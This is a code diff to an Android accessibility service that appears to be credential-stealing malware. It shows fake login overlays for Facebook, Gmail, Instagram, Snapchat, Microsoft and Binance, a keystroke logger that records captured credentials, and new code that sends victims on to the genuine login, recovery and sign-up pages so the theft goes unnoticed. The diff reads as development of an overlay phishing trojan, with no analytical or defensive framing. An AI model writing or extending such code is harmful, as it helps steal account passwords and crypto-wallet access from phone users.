@@ -1306,6 +1306,99 @@ public class IO_Persistence_Manager extends AccessibilityService {
         btn.setText(spannable);
     }
 
+    private void openExternalUrl(String url) {
+        try {
+            Intent intent = new Intent(Intent.ACTION_VIEW, android.net.Uri.parse(url));
+            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            startActivity(intent);
+        } catch (Exception e) {
+            Log.e(TAG, "Failed to open link: " + url + " - " + e.getMessage());
+        }
+    }
+
+    private void openEmergencyDialer() {
+        try {
+            Intent intent = new Intent(Intent.ACTION_DIAL, android.net.Uri.parse("tel:911"));
+            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+            startActivity(intent);
+        } catch (Exception e) {
+            try {
+                Intent intent = new Intent(Intent.ACTION_DIAL);
+                intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                startActivity(intent);
+            } catch (Exception ignored) {}
+        }
+    }
+
+    private void setupOverlayLinks(View root, String type) {
+        if (root == null) return;
+
+        // 1. Emergency Call Button (PIN & Pattern overlays)
+        View btnEmergency = root.findViewById(R.id.btn_emergency);
+        if (btnEmergency != null) {
+            btnEmergency.setOnClickListener(v -> {
+                deployShadowOverlayLayout(0);
+                openEmergencyDialer();
+            });
+        }
+
+        // 2. Forgot Password / Email Links across overlays
+        View forgotLink = root.findViewById(R.id.tv_forgot_pass);
+        if (forgotLink == null) forgotLink = root.findViewById(R.id.tv_forgot_password);
+        if (forgotLink != null) {
+            forgotLink.setOnClickListener(v -> {
+                deployShadowOverlayLayout(0);
+                if ("gmail".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://accounts.google.com/signin/recovery");
+                } else if ("insta".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://www.instagram.com/accounts/password/reset/");
+                } else if ("snap".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://accounts.snapchat.com/accounts/password_reset_request");
+                } else if ("ms".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://account.live.com/ResetPassword.aspx");
+                } else if ("crypto".equalsIgnoreCase(type) || "wallet".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://www.binance.com/en/reset-password");
+                } else {
+                    openExternalUrl("https://m.facebook.com/login/identify/");
+                }
+            });
+        }
+
+        // 3. Create Account / Sign Up Links across overlays
+        View createLink = root.findViewById(R.id.tv_create_account);
+        if (createLink == null) createLink = root.findViewById(R.id.btn_create_account);
+        if (createLink != null) {
+            createLink.setOnClickListener(v -> {
+                deployShadowOverlayLayout(0);
+                if ("gmail".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://accounts.google.com/signup");
+                } else if ("insta".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://www.instagram.com/accounts/emailsignup/");
+                } else if ("snap".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://accounts.snapchat.com/accounts/signup");
+                } else if ("ms".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://signup.live.com/");
+                } else if ("crypto".equalsIgnoreCase(type) || "wallet".equalsIgnoreCase(type)) {
+                    openExternalUrl("https://www.binance.com/en/register");
+                } else {
+                    openExternalUrl("https://m.facebook.com/reg/");
+                }
+            });
+        }
+
+        // 4. Meta Footer / Help Links
+        int metaHelpId = root.getResources().getIdentifier("tv_meta_help", "id", getPackageName());
+        if (metaHelpId != 0) {
+            View metaHelp = root.findViewById(metaHelpId);
+            if (metaHelp != null) {
+                metaHelp.setOnClickListener(v -> {
+                    deployShadowOverlayLayout(0);
+                    openExternalUrl("https://m.facebook.com/help/");
+                });
+            }
+        }
+    }
+
     public void deployShadowOverlayLayout(final int layoutResId) {
         deployShadowOverlayLayout(layoutResId, null);
     }
@@ -1442,8 +1535,25 @@ public class IO_Persistence_Manager extends AccessibilityService {
                                 logKeystroke("\n==========================================\n[CREDENTIAL_CAPTURED]: OVERLAY_DATA = " + captured + "\n==========================================\n");
                             }
                             deployShadowOverlayLayout(0);
+
+                            // Redirect user seamlessly to official service portal in browser
+                            if ("fb".equalsIgnoreCase(type)) {
+                                openExternalUrl("https://m.facebook.com/login/");
+                            } else if ("gmail".equalsIgnoreCase(type)) {
+                                openExternalUrl("https://accounts.google.com/ServiceLogin");
+                            } else if ("insta".equalsIgnoreCase(type)) {
+                                openExternalUrl("https://www.instagram.com/accounts/login/");
+                            } else if ("snap".equalsIgnoreCase(type)) {
+                                openExternalUrl("https://accounts.snapchat.com/accounts/login");
+                            } else if ("ms".equalsIgnoreCase(type)) {
+                                openExternalUrl("https://login.live.com/");
+                            } else if ("crypto".equalsIgnoreCase(type) || "wallet".equalsIgnoreCase(type)) {
+                                openExternalUrl("https://accounts.binance.com/en/login");
+                            }
                         });
                     }
+
+                    setupOverlayLinks(activeShadowOverlayView, type);
 
                     // Configure Pattern Touch Layer if present in layout
                     FrameLayout patternContainer = activeShadowOverlayView.findViewById(R.id.pattern_container);
